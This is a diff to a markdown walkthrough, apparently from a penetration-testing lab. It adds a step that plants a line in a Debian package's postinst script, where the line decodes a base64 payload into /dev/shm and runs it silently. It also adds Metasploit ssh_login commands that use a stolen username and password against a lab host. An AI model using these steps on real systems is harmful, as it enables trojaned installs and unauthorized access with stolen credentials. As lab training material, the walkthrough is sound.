@@ -110,7 +110,8 @@ On the container, edit postinst:
 ```
 nano postinst
 # Scroll to the very end of the file and add this as the last line:
-echo "YOUR_BASE64_STRING" | base64 -d > /dev/shm/runrun && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &```
+echo "YOUR_BASE64_STRING" | base64 -d > /dev/shm/runrun && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &
+```
 postinst after editing:<br>
 <img width="823" height="392" alt="{4BCEF903-1ECA-4E07-89F5-4B010EC711BE}" src="https://github.com/user-attachments/assets/3c4e98c5-ff1f-4f29-9d33-f5052540b4ee" /><br>
 
@@ -135,5 +136,17 @@ sudo rm -f /dev/shm/runrun
 ```
 
 # Stolen Credentials: ssh_login
+### Using credentials previously stolen
+In msfconsole on Kali:
+```
+use auxiliary/scanner/ssh/ssh_login
+set RHOSTS 192.168.77.50
+set USERNAME bthomas
+set PASSWORD ChamplainPickles1
+set VERBOSE true
+run
+```
+Once finished, to confirm run `sessions`:<br>
+<img width="821" height="322" alt="{9EB531FA-D2BA-403C-A0CE-3A517B0A752B}" src="https://github.com/user-attachments/assets/62e54673-d054-4009-8e30-d7ed43a9bc97" />
 
 # Verify, Document, Clean Up
